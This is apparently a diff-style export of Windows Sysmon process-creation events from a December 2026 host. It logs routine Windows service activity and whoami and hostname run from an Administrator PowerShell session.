+ParentProcessGuid: {cc616098-f6f7-6b19-2400-000000000300}
+ParentProcessId: 1832
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3816","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:45 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:43.232
+ProcessGuid: {cc616098-1383-6b1a-fe04-000000000300}
+ProcessId: 7496
+Image: C:\Windows\System32\whoami.exe
+FileVersion: 10.0.26100.1882 (WinBuild.160101.0800)
+Description: whoami - displays logged on user information
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: whoami.exe
+CommandLine: ""C:\WINDOWS\system32\whoami.exe""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=956692DADC5B2CEB46E9219F7A5BEFFA,SHA256=23240EF9F8B0A9A324110B1C2331DE31DC1B0E08F5359CB707E51A939AF56CD3,IMPHASH=E4464BCD92DF7AC69CCD074CB9C0EFED
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3813","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:43 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:43.219
+ProcessGuid: {cc616098-1383-6b1a-fd04-000000000300}
+ProcessId: 8404
+Image: C:\Windows\System32\HOSTNAME.EXE
+FileVersion: 10.0.26100.2161 (WinBuild.160101.0800)
+Description: Hostname APP
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: hostname.exe
+CommandLine: ""C:\WINDOWS\system32\HOSTNAME.EXE""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=0411E7CFE0D452AFE541C1EA45033168,SHA256=8FF283FB7A282A9B2B30235016669DFE795665BCBB254FD17AC31FA9308D89D9,IMPHASH=8CB84C534505B1E47EF25FA2CD9A16BB
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3812","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:43 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:42.926
+ProcessGuid: {cc616098-1382-6b1a-fc04-000000000300}
+ProcessId: 9996
+Image: C:\Windows\System32\HOSTNAME.EXE
+FileVersion: 10.0.26100.2161 (WinBuild.160101.0800)
+Description: Hostname APP
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: hostname.exe
+CommandLine: ""C:\WINDOWS\system32\HOSTNAME.EXE""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=0411E7CFE0D452AFE541C1EA45033168,SHA256=8FF283FB7A282A9B2B30235016669DFE795665BCBB254FD17AC31FA9308D89D9,IMPHASH=8CB84C534505B1E47EF25FA2CD9A16BB
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3811","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:42 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:42.670
+ProcessGuid: {cc616098-1382-6b1a-fb04-000000000300}
+ProcessId: 10204
+Image: C:\Windows\System32\HOSTNAME.EXE
+FileVersion: 10.0.26100.2161 (WinBuild.160101.0800)
+Description: Hostname APP
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: hostname.exe
+CommandLine: ""C:\WINDOWS\system32\HOSTNAME.EXE""
+CurrentDirectory: C:\Users\Administrator\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=0411E7CFE0D452AFE541C1EA45033168,SHA256=8FF283FB7A282A9B2B30235016669DFE795665BCBB254FD17AC31FA9308D89D9,IMPHASH=8CB84C534505B1E47EF25FA2CD9A16BB
+ParentProcessGuid: {cc616098-0f25-6b1a-a604-000000000300}
+ParentProcessId: 6308
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentUser: WIN-9UADL7S1REJ\Administrator","1","5",,"4","1","0","-9223372036854775808","3810","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:42 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:39.645
+ProcessGuid: {cc616098-137f-6b1a-f904-000000000300}
+ProcessId: 9664
+Image: C:\Windows\System32\svchost.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Host Process for Windows Services
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: svchost.exe
+CommandLine: C:\WINDOWS\System32\svchost.exe -k netsvcs -p -s NetSetupSvc
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=7B88D0896FBF43469A9959D59824A514,SHA256=53A39B900E3BFBF384ACD13F0FC2329FA8D42B61E993D8ED5ADF3A1428005D26,IMPHASH=DE43BD45CC98C143357416C7519ECCFD
+ParentProcessGuid: {cc616098-f6f6-6b19-0b00-000000000300}
+ParentProcessId: 828
+ParentImage: C:\Windows\System32\services.exe
+ParentCommandLine: C:\WINDOWS\system32\services.exe
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3809","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:39 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:37.532
+ProcessGuid: {cc616098-137d-6b1a-f504-000000000300}
+ProcessId: 9980
+Image: C:\Windows\UUS\amd64\MoNotificationUx.exe
+FileVersion: 1451.2512.5042.0
+Description: Notifications host process
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: MoNotificationUx.exe
+CommandLine: C:\WINDOWS\uus\AMD64\MoNotificationUx.exe /ClearActiveNotifications /CV YbowYbja4EWBEyIz.1.0.0
+CurrentDirectory: C:\WINDOWS\system32\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=61F44B32B7E3353E3489DED6BE6DF7E9,SHA256=6FA2B555EC4B7D60E72A74A7FB34DEE2CF28ADCC5E92275C6562BEBEBBD335D0,IMPHASH=FBF565F1908D20082815A7EDDE3555F6
+ParentProcessGuid: {cc616098-1377-6b1a-df04-000000000300}
+ParentProcessId: 8976
+ParentImage: C:\Windows\UUS\amd64\MoUsoCoreWorker.exe
+ParentCommandLine: ""C:\WINDOWS\uus\AMD64\MoUsoCoreWorker.exe"" useprivatenamespaces
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3808","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:37 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:34.649
+ProcessGuid: {cc616098-137a-6b1a-f204-000000000300}
+ProcessId: 9652
+Image: C:\Windows\System32\directxdatabaseupdater.exe
+FileVersion: 10.0.26100.7309 (WinBuild.160101.0800)
+Description: DirectX Database Updater
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: DirectXDatabaseUpdater.exe
+CommandLine: ""C:\WINDOWS\system32\directxdatabaseupdater.exe""
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=BD521B4F292E8C5BAD8BB96B145940C3,SHA256=311B1351AAF37ABE36FBD884A25CDEFF2FFEB6BB09FCE7411AE5619FA06AB93D,IMPHASH=74B611F908F64357720ABBF5DAF48BF3
+ParentProcessGuid: {cc616098-f6f7-6b19-2400-000000000300}
+ParentProcessId: 1832
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3802","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:34 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:34.506
+ProcessGuid: {cc616098-137a-6b1a-f104-000000000300}
+ProcessId: 9592
+Image: C:\Windows\System32\smartscreen.exe
+FileVersion: 10.0.26100.32230 (WinBuild.160101.0800)
+Description: Windows Defender SmartScreen
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: smartscreen.exe
+CommandLine: C:\Windows\System32\smartscreen.exe -Embedding
+CurrentDirectory: C:\WINDOWS\system32\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=B08B764F52DA253AD8A83E655C217767,SHA256=731ECB768EA73BDA5122D1EA6A553563519E9A342DC4159DFC46A576C9FF1124,IMPHASH=C84171DF6E7F087EA4E625CCCE2AB167
+ParentProcessGuid: {cc616098-f6f6-6b19-0d00-000000000300}
+ParentProcessId: 980
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k DcomLaunch -p
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3801","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:34 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:34.490
+ProcessGuid: {cc616098-137a-6b1a-f004-000000000300}
+ProcessId: 9532
+Image: C:\Windows\System32\svchost.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Host Process for Windows Services
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: svchost.exe
+CommandLine: C:\WINDOWS\System32\svchost.exe -k netsvcs -p -s PushToInstall
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=7B88D0896FBF43469A9959D59824A514,SHA256=53A39B900E3BFBF384ACD13F0FC2329FA8D42B61E993D8ED5ADF3A1428005D26,IMPHASH=DE43BD45CC98C143357416C7519ECCFD
+ParentProcessGuid: {cc616098-f6f6-6b19-0b00-000000000300}
+ParentProcessId: 828
+ParentImage: C:\Windows\System32\services.exe
+ParentCommandLine: C:\WINDOWS\system32\services.exe
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3800","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:34 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:34.477
+ProcessGuid: {cc616098-137a-6b1a-ef04-000000000300}
+ProcessId: 9500
+Image: C:\Windows\System32\svchost.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Host Process for Windows Services
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: svchost.exe
+CommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -s LxpSvc
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=7B88D0896FBF43469A9959D59824A514,SHA256=53A39B900E3BFBF384ACD13F0FC2329FA8D42B61E993D8ED5ADF3A1428005D26,IMPHASH=DE43BD45CC98C143357416C7519ECCFD
+ParentProcessGuid: {cc616098-f6f6-6b19-0b00-000000000300}
+ParentProcessId: 828
+ParentImage: C:\Windows\System32\services.exe
+ParentCommandLine: C:\WINDOWS\system32\services.exe
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3799","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:34 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:34.462
+ProcessGuid: {cc616098-137a-6b1a-ec04-000000000300}
+ProcessId: 9420
+Image: C:\Windows\System32\sc.exe
+FileVersion: 10.0.26100.4484 (WinBuild.160101.0800)
+Description: Service Control Manager Configuration Tool
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: sc.exe
+CommandLine: ""C:\WINDOWS\system32\sc.exe"" start pushtoinstall login
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=C8F632A326219F85927B3F33A13F7C7D,SHA256=A452BFCB6000D03942DDFADDCDA5A7EB121447ED99B1BA090446B4A989F1F7AE,IMPHASH=42DADBD60BBC453DD1773FDC089E19B7
+ParentProcessGuid: {cc616098-f6f7-6b19-2400-000000000300}
+ParentProcessId: 1832
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3798","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:34 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:34.463
+ProcessGuid: {cc616098-137a-6b1a-ed04-000000000300}
+ProcessId: 9428
+Image: C:\Windows\System32\taskhostw.exe
+FileVersion: 10.0.26100.7309 (WinBuild.160101.0800)
+Description: Host Process for Windows Tasks
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: taskhostw.exe
+CommandLine: taskhostw.exe
+CurrentDirectory: C:\WINDOWS\system32\
+User: WIN-9UADL7S1REJ\Administrator
+LogonGuid: {cc616098-f758-6b19-c4d4-030000000000}
+LogonId: 0x3D4C4
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: MD5=7ADEF9365BC735E5337C1BF651D13E8D,SHA256=B8BBDC0B05EE10DD81615C9BD890C5485CB1B6F731C7294C6A1114B473374653,IMPHASH=2196268E7A2880E3ADC74481297D0C4B
+ParentProcessGuid: {cc616098-f6f7-6b19-2400-000000000300}
+ParentProcessId: 1832
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3797","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:34 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:33.105
+ProcessGuid: {cc616098-1379-6b1a-eb04-000000000300}
+ProcessId: 9296
+Image: C:\Windows\WinSxS\amd64_microsoft-windows-servicingstack_31bf3856ad364e35_10.0.26100.32131_none_5563f53c6efddde8\TiWorker.exe
+FileVersion: 10.0.26100.32131 (WinBuild.160101.0800)
+Description: Windows Modules Installer Worker
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: TiWorker.exe
+CommandLine: C:\WINDOWS\winsxs\amd64_microsoft-windows-servicingstack_31bf3856ad364e35_10.0.26100.32131_none_5563f53c6efddde8\TiWorker.exe -Embedding
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=1E2D7A4A0DD95A269AFC82F23137567D,SHA256=D9BA63A002E9F9843EBCBA57E497E8733A0DFC7591D9103D0EF52CECF7BDDF41,IMPHASH=476E367A444988F01FF5A86D130F2F41
+ParentProcessGuid: {cc616098-f6f6-6b19-0d00-000000000300}
+ParentProcessId: 980
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k DcomLaunch -p
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3796","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:33 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:33.084
+ProcessGuid: {cc616098-1379-6b1a-ea04-000000000300}
+ProcessId: 9232
+Image: C:\Windows\servicing\TrustedInstaller.exe
+FileVersion: 10.0.26100.7309 (WinBuild.160101.0800)
+Description: Windows Modules Installer
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: TrustedInstaller.exe
+CommandLine: C:\WINDOWS\servicing\TrustedInstaller.exe
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=AC3589CDFA3D33268CF86F822D5887DD,SHA256=F9001ADE177042DE72ED890EFDCEA3790C95A530816A1D7FD1BB86BAE1696FD6,IMPHASH=5BBA0982ABC2CB9D77816ABBAEE436AC
+ParentProcessGuid: {cc616098-f6f6-6b19-0b00-000000000300}
+ParentProcessId: 828
+ParentImage: C:\Windows\System32\services.exe
+ParentCommandLine: C:\WINDOWS\system32\services.exe
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3795","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:33 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:33.009
+ProcessGuid: {cc616098-1379-6b1a-e904-000000000300}
+ProcessId: 7620
+Image: C:\Windows\System32\svchost.exe
+FileVersion: 10.0.26100.5074 (WinBuild.160101.0800)
+Description: Host Process for Windows Services
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: svchost.exe
+CommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s wisvc
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=7B88D0896FBF43469A9959D59824A514,SHA256=53A39B900E3BFBF384ACD13F0FC2329FA8D42B61E993D8ED5ADF3A1428005D26,IMPHASH=DE43BD45CC98C143357416C7519ECCFD
+ParentProcessGuid: {cc616098-f6f6-6b19-0b00-000000000300}
+ParentProcessId: 828
+ParentImage: C:\Windows\System32\services.exe
+ParentCommandLine: C:\WINDOWS\system32\services.exe
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3794","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:33 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:31.826
+ProcessGuid: {cc616098-1377-6b1a-e304-000000000300}
+ProcessId: 4832
+Image: C:\Windows\System32\taskhostw.exe
+FileVersion: 10.0.26100.7309 (WinBuild.160101.0800)
+Description: Host Process for Windows Tasks
+Product: Microsoft? Windows? Operating System
+Company: Microsoft Corporation
+OriginalFileName: taskhostw.exe
+CommandLine: taskhostw.exe
+CurrentDirectory: C:\WINDOWS\system32\
+User: NT AUTHORITY\SYSTEM
+LogonGuid: {cc616098-f6f6-6b19-e703-000000000000}
+LogonId: 0x3E7
+TerminalSessionId: 0
+IntegrityLevel: System
+Hashes: MD5=7ADEF9365BC735E5337C1BF651D13E8D,SHA256=B8BBDC0B05EE10DD81615C9BD890C5485CB1B6F731C7294C6A1114B473374653,IMPHASH=2196268E7A2880E3ADC74481297D0C4B
+ParentProcessGuid: {cc616098-f6f7-6b19-2400-000000000300}
+ParentProcessId: 1832
+ParentImage: C:\Windows\System32\svchost.exe
+ParentCommandLine: C:\WINDOWS\system32\svchost.exe -k netsvcs -p -s Schedule
+ParentUser: NT AUTHORITY\SYSTEM","1","5",,"4","1","0","-9223372036854775808","3793","Microsoft-Windows-Sysmon","5770385f-c22a-43e0-bf4c-06f5698ffbd9","Microsoft-Windows-Sysmon/Operational","7468","6464","WIN-9UADL7S1REJ","S-1-5-18","12/9/2026 6:50:31 PM",,,"Microsoft-Windows-Sysmon/Operational","System.UInt32[]","System.Diagnostics.Eventing.Reader.EventBookmark","Information","Info","Process Create (rule: ProcessCreate)","System.Collections.ObjectModel.ReadOnlyCollection`1[System.String]","System.Collections.Generic.List`1[System.Diagnostics.Eventing.Reader.EventProperty]"
+"Process Create:
+RuleName: -
+UtcTime: 2026-12-10 02:50:31.109
+ProcessGuid: {cc616098-1377-6b1a-df04-000000000300}
+ProcessId: 8976
+Image: C:\Windows\UUS\amd64\MoUsoCoreWorker.exe
+FileVersion: 1451.2512.5042.0
+Description: MoUSO Core Worker Process
+Product: Microsoft? Windows? Operating System
